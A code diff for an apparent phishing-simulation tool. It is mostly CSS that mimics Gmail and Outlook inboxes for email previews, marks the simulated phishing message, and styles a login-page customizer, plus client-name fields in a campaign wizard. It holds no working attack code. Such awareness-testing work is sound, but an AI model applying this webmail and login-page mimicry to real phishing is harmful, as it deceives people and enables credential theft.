@@ -677,14 +677,14 @@
 
         /* ── Email Preview Modal ── */
         .ep-overlay {
-            position: fixed; inset: 0; background: rgba(0,0,0,0.72);
-            z-index: 1000; display: flex; align-items: center; justify-content: center;
-            padding: 24px;
+            position: fixed; inset: 0; background: var(--bg-card);
+            z-index: 1000; display: flex;
+            padding: 0;
         }
         .ep-modal {
-            background: var(--bg-card); border: 1px solid var(--border);
-            border-radius: 10px; box-shadow: 0 8px 40px rgba(0,0,0,0.5);
-            width: 100%; max-width: 900px; max-height: 90vh;
+            background: var(--bg-card); border: none;
+            border-radius: 0; box-shadow: none;
+            width: 100%; height: 100%;
             display: flex; flex-direction: column; overflow: hidden;
         }
         .ep-modal-header {
@@ -781,10 +781,267 @@
         .ep-gmail.dark .ep-gmail-reply-bar { border-top-color: #333; }
         .ep-gmail-reply-btn { font-size: 13px; color: #444746; border: 1px solid #dadce0; background: none; border-radius: 4px; padding: 6px 16px; cursor: default; font-family: inherit; }
         .ep-gmail.dark .ep-gmail-reply-btn { color: #e8eaed; border-color: #5f6368; }
+
+        /* Dark mode reading view inside ep-gmail-inbox-wrap (persistent sidebar layout) */
+        /* Reading card is always white, so text must stay dark even in dark mode */
+        .ep-gmail-inbox-wrap.dark .ep-gmail-reading-card .ep-gmail-subject { color: #202124; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-reading-card .ep-gmail-sender-name { color: #202124; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-reading-card .ep-gmail-sender-email { color: #5f6368; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-reading-card .ep-gmail-date { color: #5f6368; }
+        /* Inbox rows in dark mode still need light text */
+        .ep-gmail-inbox-wrap.dark .ep-gmail-inbox-row .ep-gmail-inbox-sender { color: #e8eaed; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-inbox-subj { color: #e8eaed; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-body { color: #202124; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-body a { color: #1155CC; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-reply-btn { color: #444746; border-color: #dadce0; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-action-btn { color: #9aa0a6; border-color: #5f6368; }
+
+        /* Gmail dark mode: email body in white card (matches real Gmail behavior) */
+        .ep-gmail-reading-card {
+            background: #fff; border-radius: 8px; margin: 0; padding: 0 20px;
+            flex: 1; overflow-y: auto;
+        }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-reading-card {
+            background: #fff;
+        }
         .ep-quirk-note { font-size: 11px; color: var(--text3); background: var(--bg-elevated); border: 1px solid var(--border-sub); border-radius: 4px; padding: 8px 12px; margin-top: 12px; line-height: 1.5; }
         .ep-quirk-note strong { color: var(--text2); }
 
-        /* ── Outlook client ── */
+        /* ── View toggle (Inbox / Reading) ── */
+        .ep-view-tabs { display: flex; gap: 4px; }
+        .ep-view-btn {
+            padding: 5px 14px; font-size: 12px; font-family: inherit;
+            border: 1px solid var(--border); border-radius: 20px;
+            background: var(--bg-elevated); color: var(--text2); cursor: pointer;
+        }
+        .ep-view-btn.active { background: #6366f1; color: #fff; border-color: #6366f1; }
+        .ep-view-btn:hover:not(.active) { border-color: #6366f1; color: #6366f1; }
+
+        /* ── Marker toggle ── */
+        .hide-markers .phishing-target { outline: none !important; }
+        .hide-markers .phishing-target::after { display: none !important; }
+        .hide-markers .ep-quirk-note { display: none !important; }
+
+        /* ── Gmail inbox (full layout) ── */
+        .ep-gmail-inbox-wrap { display: flex; border-radius: 6px; overflow: hidden; box-shadow: 0 1px 8px rgba(0,0,0,0.12); font-family: 'Google Sans', Roboto, Arial, sans-serif; }
+
+        /* Sidebar */
+        .ep-gmail-sidebar { width: 200px; flex-shrink: 0; background: #f6f8fc; padding: 8px 0; overflow-y: auto; overflow-x: hidden; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-sidebar { background: #1a1a1a; }
+        .ep-gmail-compose-btn { margin: 4px 12px 12px; padding: 10px 20px; background: #c2e7ff; color: #001d35; border: none; border-radius: 16px; font-size: 14px; font-weight: 500; cursor: default; display: flex; align-items: center; gap: 10px; font-family: inherit; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-compose-btn { background: #004a77; color: #c2e7ff; }
+        .ep-gmail-compose-btn .ep-gmail-nav-icon { filter: brightness(0) saturate(100%); }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-compose-btn .ep-gmail-nav-icon { filter: invert(70%) sepia(30%) saturate(500%) hue-rotate(180deg); }
+        .ep-gmail-nav-item { display: flex; align-items: center; padding: 0 12px 0 24px; height: 32px; font-size: 13px; color: #444746; cursor: default; border-radius: 0 16px 16px 0; margin-right: 12px; gap: 12px; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-nav-item { color: #c4c7c5; }
+        .ep-gmail-nav-item.active { background: #d3e3fd; color: #001d35; font-weight: 600; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-nav-item.active { background: #004a77; color: #c2e7ff; }
+        .ep-gmail-nav-item .ep-nav-count { margin-left: auto; font-size: 12px; font-weight: 500; }
+        .ep-gmail-nav-icon { width: 20px; height: 20px; flex-shrink: 0; opacity: 0.7; filter: brightness(0); }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-nav-icon { filter: none; }
+        .ep-gmail-nav-item.active .ep-gmail-nav-icon { opacity: 1; }
+        .ep-gmail-nav-divider { height: 1px; background: #e0e0e0; margin: 6px 16px; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-nav-divider { background: #333; }
+        .ep-gmail-nav-label { font-size: 11px; color: #444746; text-transform: uppercase; letter-spacing: 0.5px; font-weight: 500; padding: 10px 24px 4px; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-nav-label { color: #9aa0a6; }
+        .ep-gmail-cattab-icon { width: 20px; height: 20px; opacity: 0.6; filter: brightness(0); }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-cattab-icon { filter: none; }
+        .ep-gmail-cattab.active .ep-gmail-cattab-icon { opacity: 1; }
+        .ep-gmail-toolbar-icon-img { width: 20px; height: 20px; opacity: 0.7; vertical-align: middle; filter: brightness(0); }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-toolbar-icon-img { filter: none; }
+        .ep-gmail-row-icon { width: 18px; height: 18px; opacity: 0.4; vertical-align: middle; filter: brightness(0); }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-row-icon { filter: none; }
+        .ep-gmail-row-icon.starred { opacity: 1; filter: none; }
+        .ep-gmail-logo-img { height: 29px; }
+
+        /* Main content area */
+        .ep-gmail-inbox-main { flex: 1; min-width: 0; display: flex; flex-direction: column; background: #fff; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-inbox-main { background: #1e1e1e; }
+
+        /* Top search bar */
+        .ep-gmail-topbar { background: #f6f8fc; padding: 8px 16px; display: flex; align-items: center; gap: 12px; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-topbar { background: #1a1a1a; }
+        .ep-gmail-search { flex: 1; background: #eaf1fb; border-radius: 24px; padding: 8px 16px; font-size: 14px; color: #3c4043; display: flex; align-items: center; gap: 10px; max-width: 700px; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-search { background: #303134; color: #e8eaed; }
+        .ep-gmail-search-icon { color: #5f6368; font-size: 16px; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-search-icon { color: #9aa0a6; }
+        .ep-gmail-topbar-right { display: flex; align-items: center; gap: 10px; margin-left: auto; }
+        .ep-gmail-topbar-icon { width: 32px; height: 32px; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 16px; color: #5f6368; cursor: default; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-topbar-icon { color: #9aa0a6; }
+        .ep-gmail-topbar-avatar { width: 32px; height: 32px; border-radius: 50%; background: #8e24aa; display: flex; align-items: center; justify-content: center; font-size: 14px; font-weight: 600; color: #fff; }
+
+        /* Toolbar row */
+        .ep-gmail-toolbar { display: flex; align-items: center; padding: 4px 16px; border-bottom: 1px solid #f1f3f4; font-size: 12px; color: #5f6368; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-toolbar { border-bottom-color: #333; color: #9aa0a6; }
+        .ep-gmail-toolbar-left { display: flex; align-items: center; gap: 8px; }
+        .ep-gmail-toolbar-btn { background: none; border: none; color: inherit; font-size: 14px; padding: 4px 6px; cursor: default; border-radius: 4px; }
+        .ep-gmail-toolbar-right { margin-left: auto; font-size: 12px; }
+
+        /* Category tabs */
+        .ep-gmail-cattabs { display: flex; border-bottom: 1px solid #f1f3f4; background: #fff; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-cattabs { border-bottom-color: #333; background: #1e1e1e; }
+        .ep-gmail-cattab { flex: 1; padding: 10px 16px; font-size: 13px; color: #5f6368; border-bottom: 3px solid transparent; cursor: default; display: flex; flex-direction: column; gap: 2px; text-align: left; min-width: 0; }
+        .ep-gmail-cattab-top { display: flex; align-items: center; gap: 6px; }
+        .ep-gmail-cattab.active { border-bottom-color: #1a73e8; }
+        .ep-gmail-cattab.active .ep-gmail-cattab-top { color: #1a73e8; font-weight: 500; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-cattab { color: #9aa0a6; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-cattab.active .ep-gmail-cattab-top { color: #8ab4f8; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-cattab.active { border-bottom-color: #8ab4f8; }
+        .ep-gmail-cattab-badge { font-size: 11px; background: #1a73e8; color: #fff; padding: 0px 6px; border-radius: 8px; font-weight: 500; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-cattab-badge { background: #8ab4f8; color: #1e1e1e; }
+        .ep-gmail-cattab-preview { font-size: 11px; color: #5f6368; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-cattab-preview { color: #9aa0a6; }
+
+        /* Email rows */
+        .ep-gmail-inbox-row { display: flex; align-items: center; padding: 0 8px 0 0; height: 40px; border-bottom: 1px solid transparent; cursor: pointer; transition: box-shadow 0.15s; font-family: Roboto, Arial, sans-serif; position: relative; }
+        .ep-gmail-inbox-row:hover { box-shadow: inset 1px 0 0 #dadce0, inset -1px 0 0 #dadce0, 0 1px 2px 0 rgba(60,64,67,0.3), 0 1px 3px 1px rgba(60,64,67,0.15); z-index: 1; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-inbox-row:hover { box-shadow: inset 1px 0 0 #444, inset -1px 0 0 #444, 0 1px 3px rgba(0,0,0,0.4); }
+        .ep-gmail-inbox-row.unread { background: #fff; }
+        .ep-gmail-inbox-row.read { background: #f2f6fc; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-inbox-row.unread { background: #2a2a2a; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-inbox-row.read { background: #1e1e1e; }
+        .ep-gmail-inbox-row.phishing-target { background: #fff; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-inbox-row.phishing-target { background: #2a2a2a; }
+        .ep-gmail-inbox-check { width: 56px; flex-shrink: 0; display: flex; align-items: center; padding-left: 8px; gap: 4px; }
+        .ep-gmail-inbox-check input[type=checkbox] { width: 16px; height: 16px; accent-color: #1a73e8; cursor: default; }
+        .ep-gmail-inbox-star { color: #dadce0; font-size: 18px; cursor: pointer; width: 24px; text-align: center; line-height: 1; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-inbox-star { color: #5f6368; }
+        .ep-gmail-inbox-star.starred { color: #f4b400; }
+        .ep-gmail-inbox-imp { color: #dadce0; font-size: 14px; width: 20px; text-align: center; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-inbox-imp { color: #5f6368; }
+        .ep-gmail-inbox-sender { width: 200px; flex-shrink: 0; font-size: 14px; color: #202124; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; padding-right: 12px; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-inbox-sender { color: #e8eaed; }
+        .ep-gmail-inbox-row.unread .ep-gmail-inbox-sender { font-weight: 700; }
+        .ep-gmail-inbox-snippet { flex: 1; min-width: 0; display: flex; align-items: center; font-size: 14px; overflow: hidden; }
+        .ep-gmail-inbox-subj { color: #202124; white-space: nowrap; flex-shrink: 0; max-width: 50%; overflow: hidden; text-overflow: ellipsis; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-inbox-subj { color: #e8eaed; }
+        .ep-gmail-inbox-row.unread .ep-gmail-inbox-subj { font-weight: 700; }
+        .ep-gmail-inbox-sep { color: #5f6368; margin: 0 4px; flex-shrink: 0; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-inbox-sep { color: #9aa0a6; }
+        .ep-gmail-inbox-preview { color: #5f6368; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; flex: 1; min-width: 0; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-inbox-preview { color: #9aa0a6; }
+        .ep-gmail-inbox-date { width: 72px; flex-shrink: 0; text-align: right; font-size: 12px; color: #5f6368; padding-right: 4px; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-inbox-date { color: #9aa0a6; }
+        .ep-gmail-inbox-row.unread .ep-gmail-inbox-date { font-weight: 700; color: #202124; }
+        .ep-gmail-inbox-wrap.dark .ep-gmail-inbox-row.unread .ep-gmail-inbox-date { color: #e8eaed; }
+        .ep-gmail-inbox-row.phishing-target { outline: 2px solid #ef4444; outline-offset: -2px; border-radius: 2px; }
+        .ep-gmail-inbox-row.phishing-target::after { content: 'PHISHING EMAIL'; position: absolute; right: 80px; top: 50%; transform: translateY(-50%); font-size: 9px; background: #ef4444; color: #fff; padding: 1px 6px; border-radius: 3px; font-weight: 700; letter-spacing: 0.5px; pointer-events: none; }
+
+        /* ── Outlook full layout (OWA style) ── */
+        .ep-outlook-inbox-wrap { display: flex; border-radius: 6px; overflow: hidden; box-shadow: 0 1px 8px rgba(0,0,0,0.12); font-family: 'Segoe UI', Calibri, Arial, sans-serif; height: 100%; }
+
+        /* Outlook sidebar */
+        .ep-outlook-sidebar { width: 200px; flex-shrink: 0; background: #f5f5f5; padding: 8px 0; overflow-y: auto; overflow-x: hidden; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-sidebar { background: #292827; }
+        .ep-outlook-new-mail-btn { margin: 8px 12px 14px; padding: 8px 18px; background: #0078d4; color: #fff; border: none; border-radius: 4px; font-size: 13px; font-weight: 600; cursor: default; display: flex; align-items: center; gap: 8px; font-family: inherit; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-new-mail-btn { background: #2b88d8; }
+        .ep-outlook-nav-item { display: flex; align-items: center; padding: 6px 12px 6px 16px; font-size: 13px; color: #323130; cursor: default; gap: 10px; position: relative; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-nav-item { color: #d2d0ce; }
+        .ep-outlook-nav-item:hover { background: #e8e8e8; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-nav-item:hover { background: #383736; }
+        .ep-outlook-nav-item.active { background: #e8f0fe; font-weight: 600; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-nav-item.active { background: #383736; color: #f3f2f1; }
+        .ep-outlook-nav-item.active::before { content: ''; position: absolute; left: 0; top: 4px; bottom: 4px; width: 3px; background: #0078d4; border-radius: 0 2px 2px 0; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-nav-item.active::before { background: #2b88d8; }
+        .ep-outlook-nav-icon { font-size: 16px; width: 20px; text-align: center; flex-shrink: 0; opacity: 0.8; }
+        .ep-outlook-nav-count { margin-left: auto; font-size: 11px; font-weight: 500; color: #605e5c; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-nav-count { color: #8a8886; }
+        .ep-outlook-nav-divider { height: 1px; background: #e0e0e0; margin: 6px 16px; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-nav-divider { background: #3d3c3b; }
+        .ep-outlook-nav-label { font-size: 11px; color: #605e5c; text-transform: uppercase; letter-spacing: 0.3px; font-weight: 600; padding: 10px 16px 4px; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-nav-label { color: #8a8886; }
+
+        /* Outlook topbar */
+        .ep-outlook-topbar { background: #0078d4; padding: 6px 16px; display: flex; align-items: center; gap: 12px; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-topbar { background: #104a84; }
+        .ep-outlook-topbar-logo { color: #fff; font-size: 14px; font-weight: 600; display: flex; align-items: center; gap: 6px; letter-spacing: 0.3px; }
+        .ep-outlook-topbar-logo-icon { width: 20px; height: 20px; background: rgba(255,255,255,0.25); border-radius: 3px; display: flex; align-items: center; justify-content: center; font-size: 12px; font-weight: 800; color: #fff; }
+        .ep-outlook-search { flex: 1; background: rgba(255,255,255,0.2); border-radius: 4px; padding: 6px 12px; font-size: 13px; color: rgba(255,255,255,0.85); display: flex; align-items: center; gap: 8px; max-width: 500px; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-search { background: rgba(255,255,255,0.12); }
+        .ep-outlook-topbar-right { display: flex; align-items: center; gap: 8px; margin-left: auto; }
+        .ep-outlook-topbar-icon { width: 28px; height: 28px; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 14px; color: rgba(255,255,255,0.85); cursor: default; }
+        .ep-outlook-topbar-icon:hover { background: rgba(255,255,255,0.15); }
+        .ep-outlook-topbar-avatar { width: 28px; height: 28px; border-radius: 50%; background: #8764b8; display: flex; align-items: center; justify-content: center; font-size: 12px; font-weight: 600; color: #fff; }
+
+        /* Outlook main content */
+        .ep-outlook-inbox-main { flex: 1; min-width: 0; display: flex; flex-direction: column; background: #fff; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-inbox-main { background: #201f1e; }
+
+        /* Outlook toolbar */
+        .ep-outlook-toolbar { display: flex; align-items: center; padding: 6px 16px; border-bottom: 1px solid #edebe9; font-size: 12px; color: #605e5c; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-toolbar { border-bottom-color: #3d3c3b; color: #8a8886; }
+        .ep-outlook-toolbar-left { display: flex; align-items: center; gap: 4px; }
+        .ep-outlook-toolbar-btn { background: none; border: none; color: #323130; font-size: 12px; padding: 4px 8px; border-radius: 2px; cursor: default; font-family: inherit; display: flex; align-items: center; gap: 4px; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-toolbar-btn { color: #d2d0ce; }
+        .ep-outlook-toolbar-btn:hover { background: #f3f2f1; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-toolbar-btn:hover { background: #3d3c3b; }
+        .ep-outlook-toolbar-sep { width: 1px; height: 16px; background: #edebe9; margin: 0 4px; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-toolbar-sep { background: #3d3c3b; }
+        .ep-outlook-toolbar-right { margin-left: auto; font-size: 12px; }
+
+        /* Outlook focused/other tabs */
+        .ep-outlook-focused-tabs { display: flex; border-bottom: 1px solid #edebe9; background: #fff; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-focused-tabs { border-bottom-color: #3d3c3b; background: #201f1e; }
+        .ep-outlook-focused-tab { padding: 10px 20px; font-size: 13px; color: #605e5c; border-bottom: 2px solid transparent; cursor: default; font-weight: 400; }
+        .ep-outlook-focused-tab.active { border-bottom-color: #0078d4; color: #0078d4; font-weight: 600; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-focused-tab { color: #8a8886; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-focused-tab.active { color: #2b88d8; border-bottom-color: #2b88d8; }
+
+        /* Outlook inbox header (inside main) */
+        .ep-outlook-inbox-header { background: #fff; padding: 10px 16px; display: flex; align-items: center; justify-content: space-between; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-inbox-header { background: #201f1e; }
+        .ep-outlook-inbox-header-title { font-size: 16px; font-weight: 600; color: #323130; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-inbox-header-title { color: #f3f2f1; }
+        .ep-outlook-inbox-header-filter { font-size: 12px; color: #0078d4; cursor: default; }
+
+        /* Outlook inbox rows */
+        .ep-outlook-inbox-list { background: #fff; flex: 1; overflow-y: auto; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-inbox-list { background: #201f1e; }
+        .ep-outlook-inbox-row { display: flex; align-items: flex-start; padding: 10px 16px; border-bottom: 1px solid #f3f2f1; cursor: pointer; transition: background 0.1s; font-family: 'Segoe UI', Calibri, Arial, sans-serif; position: relative; padding-left: 22px; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-inbox-row { border-bottom-color: #2d2d2d; }
+        .ep-outlook-inbox-row:hover { background: #f5f5f5; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-inbox-row:hover { background: #2b2a29; }
+        .ep-outlook-inbox-row.unread { background: #fff; }
+        .ep-outlook-inbox-row.read { background: #fafafa; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-inbox-row.unread { background: #201f1e; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-inbox-row.read { background: #1a1918; }
+        .ep-outlook-inbox-row.unread::before { content: ''; position: absolute; left: 0; top: 0; bottom: 0; width: 4px; background: #0078d4; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-inbox-row.unread::before { background: #2b88d8; }
+        .ep-outlook-inbox-avatar { width: 36px; height: 36px; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 14px; font-weight: 600; color: #fff; flex-shrink: 0; margin-right: 12px; margin-top: 2px; }
+        .ep-outlook-inbox-content { flex: 1; min-width: 0; }
+        .ep-outlook-inbox-toprow { display: flex; align-items: center; justify-content: space-between; margin-bottom: 2px; }
+        .ep-outlook-inbox-sender-name { font-size: 13px; color: #323130; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-inbox-sender-name { color: #f3f2f1; }
+        .ep-outlook-inbox-row.unread .ep-outlook-inbox-sender-name { font-weight: 600; }
+        .ep-outlook-inbox-time { font-size: 11px; color: #605e5c; white-space: nowrap; margin-left: 8px; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-inbox-time { color: #8a8886; }
+        .ep-outlook-inbox-row.unread .ep-outlook-inbox-time { color: #0078d4; font-weight: 600; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-inbox-row.unread .ep-outlook-inbox-time { color: #2b88d8; }
+        .ep-outlook-inbox-subj { font-size: 12px; color: #323130; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; margin-bottom: 2px; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-inbox-subj { color: #d2d0ce; }
+        .ep-outlook-inbox-row.unread .ep-outlook-inbox-subj { font-weight: 600; color: #000; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-inbox-row.unread .ep-outlook-inbox-subj { color: #f3f2f1; }
+        .ep-outlook-inbox-preview-text { font-size: 12px; color: #605e5c; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-inbox-preview-text { color: #8a8886; }
+        .ep-outlook-inbox-row.phishing-target { outline: 2px solid #ef4444; outline-offset: -2px; border-radius: 2px; }
+        .ep-outlook-inbox-row.phishing-target::after { content: 'PHISHING EMAIL'; position: absolute; right: 12px; bottom: 4px; font-size: 9px; background: #ef4444; color: #fff; padding: 1px 6px; border-radius: 3px; font-weight: 700; letter-spacing: 0.5px; pointer-events: none; }
+        .ep-outlook-inbox-flag { color: #a4262c; font-size: 12px; margin-left: auto; padding-left: 8px; }
+
+        /* Outlook reading card */
+        .ep-outlook-reading-card { background: #fff; flex: 1; overflow-y: auto; padding: 0 24px; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-reading-card { background: #fff; }
+        .ep-outlook-reading-card .ep-outlook-subj { color: #323130; }
+        .ep-outlook-reading-card .ep-outlook-sender-name { color: #323130; }
+        .ep-outlook-reading-card .ep-outlook-to { color: #605e5c; }
+        .ep-outlook-reading-card .ep-outlook-date { color: #605e5c; }
+        .ep-outlook-reading-card .ep-outlook-body { color: #323130; }
+        .ep-outlook-reading-card .ep-outlook-body a { color: #0563C1; }
+
+        /* Outlook action buttons (reading view) */
+        .ep-outlook-action-btn { font-size: 12px; color: #323130; border: 1px solid #edebe9; background: none; border-radius: 2px; padding: 6px 14px; cursor: default; font-family: inherit; }
+        .ep-outlook-inbox-wrap.dark .ep-outlook-action-btn { color: #323130; border-color: #edebe9; }
+
+        /* Outlook client (legacy single-pane — keep for compat) */
         .ep-outlook { border-radius: 6px; overflow: hidden; box-shadow: 0 1px 8px rgba(0,0,0,0.12); }
         .ep-outlook-titlebar { background: #0078D4; padding: 8px 14px; display: flex; align-items: center; gap: 10px; }
         .ep-outlook.dark .ep-outlook-titlebar { background: #104A84; }
@@ -798,23 +1055,43 @@
         .ep-outlook.dark .ep-outlook-ribbon-btn:hover { background: #3d3c3b; }
         .ep-outlook-reading { background: #fff; }
         .ep-outlook.dark .ep-outlook-reading { background: #201f1e; }
-        .ep-outlook-subj { font-size: 20px; font-weight: 600; color: #323130; padding: 16px 20px 4px; font-family: Calibri, Arial, sans-serif; }
+        .ep-outlook-subj { font-size: 20px; font-weight: 600; color: #323130; padding: 16px 20px 4px; font-family: 'Segoe UI', Calibri, Arial, sans-serif; }
         .ep-outlook.dark .ep-outlook-subj { color: #f3f2f1; }
         .ep-outlook-sender-row { display: flex; align-items: center; gap: 10px; padding: 6px 20px 12px; border-bottom: 1px solid #edebe9; }
         .ep-outlook.dark .ep-outlook-sender-row { border-bottom-color: #3d3c3b; }
         .ep-outlook-avatar { width: 32px; height: 32px; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 13px; font-weight: 600; color: #fff; flex-shrink: 0; }
-        .ep-outlook-sender-name { font-size: 13px; font-weight: 600; color: #323130; font-family: Calibri, Arial, sans-serif; }
+        .ep-outlook-sender-name { font-size: 13px; font-weight: 600; color: #323130; font-family: 'Segoe UI', Calibri, Arial, sans-serif; }
         .ep-outlook.dark .ep-outlook-sender-name { color: #f3f2f1; }
         .ep-outlook-to { font-size: 12px; color: #605e5c; }
         .ep-outlook.dark .ep-outlook-to { color: #8a8886; }
         .ep-outlook-date { font-size: 12px; color: #605e5c; margin-left: auto; }
         .ep-outlook.dark .ep-outlook-date { color: #8a8886; }
-        .ep-outlook-body { padding: 16px 20px; font-size: 14px; line-height: 1.6; color: #323130; font-family: Calibri, Arial, sans-serif; }
+        .ep-outlook-body { padding: 16px 20px; font-size: 14px; line-height: 1.6; color: #323130; font-family: 'Segoe UI', Calibri, Arial, sans-serif; }
         .ep-outlook.dark .ep-outlook-body { color: #f3f2f1; }
         .ep-outlook-body a { color: #0563C1; }
         .ep-outlook.dark .ep-outlook-body a { color: #6cb4f5; }
         .ep-outlook-body table { width: 100%; border-collapse: collapse; }
         .ep-outlook-body td { padding: 4px 8px; font-size: 13px; }
+
+        /* ── Login Page Customizer Modal ── */
+        .lpc-overlay { position: fixed; inset: 0; background: rgba(0,0,0,0.6); z-index: 5000; display: flex; align-items: center; justify-content: center; }
+        .lpc-modal { background: var(--bg); border-radius: 10px; width: 95vw; max-width: 1100px; height: 85vh; display: flex; flex-direction: column; box-shadow: 0 8px 40px rgba(0,0,0,0.4); }
+        .lpc-header { display: flex; align-items: center; justify-content: space-between; padding: 14px 20px; border-bottom: 1px solid var(--border); }
+        .lpc-header h2 { font-size: 16px; font-weight: 600; color: var(--text); margin: 0; }
+        .lpc-header-actions { display: flex; gap: 8px; align-items: center; }
+        .lpc-body { display: flex; flex: 1; min-height: 0; }
+        .lpc-sidebar { width: 300px; flex-shrink: 0; border-right: 1px solid var(--border); overflow-y: auto; padding: 16px; }
+        .lpc-sidebar h3 { font-size: 12px; font-weight: 600; color: var(--text2); text-transform: uppercase; letter-spacing: .5px; margin: 0 0 12px; }
+        .lpc-field { margin-bottom: 14px; }
+        .lpc-field-header { display: flex; align-items: center; gap: 8px; margin-bottom: 4px; }
+        .lpc-field-header label { font-size: 13px; font-weight: 500; color: var(--text); flex: 1; }
+        .lpc-field-header input[type=checkbox] { accent-color: var(--accent); }
+        .lpc-field input[type=text] { width: 100%; padding: 7px 10px; background: var(--bg-elevated); border: 1px solid var(--border); border-radius: 4px; font-size: 13px; color: var(--text); outline: none; font-family: inherit; }
+        .lpc-field input[type=text]:focus { border-color: var(--accent); }
+        .lpc-field input[type=text]:disabled { opacity: .4; }
+        .lpc-preview { flex: 1; min-width: 0; background: #e5e7eb; display: flex; align-items: center; justify-content: center; overflow: hidden; }
+        .lpc-preview iframe { width: 100%; height: 100%; border: none; background: #fff; }
+        .lpc-footer { display: flex; align-items: center; gap: 8px; padding: 12px 20px; border-top: 1px solid var(--border); justify-content: flex-end; }
     </style>
 </head>
 <body>
@@ -1077,11 +1354,41 @@
         <div class="wizard-panel" id="panel-name">
             <div class="panel-heading">Name your campaign</div>
             <div class="panel-sub">Give this campaign a name you can reference in your report.</div>
-            <div class="name-input-wrap">
+            <div class="name-input-wrap" style="max-width:600px;">
                 <label class="field-label" for="campaign-name-input">Campaign name</label>
                 <input type="text" id="campaign-name-input" placeholder="e.g. Q1 2026 Finance Phish"
                     oninput="onNameInput()" onkeydown="if(event.key==='Enter') toPanel('approach')" />
                 <div class="field-hint">Client name, department, and quarter makes a good format.</div>
+
+                <div style="display:grid;grid-template-columns:1fr 1fr;gap:12px;margin-top:20px;">
+                    <div>
+                        <label class="field-label" for="company-name-input">Client company name</label>
+                        <input type="text" id="company-name-input" placeholder="e.g. Acme Corporation" oninput="onNameInput()" />
+                    </div>
+                    <div>
+                        <label class="field-label" for="company-short-input">Short name</label>
+                        <input type="text" id="company-short-input" placeholder="e.g. Acme" oninput="onNameInput()" />
+                    </div>
+                </div>
+
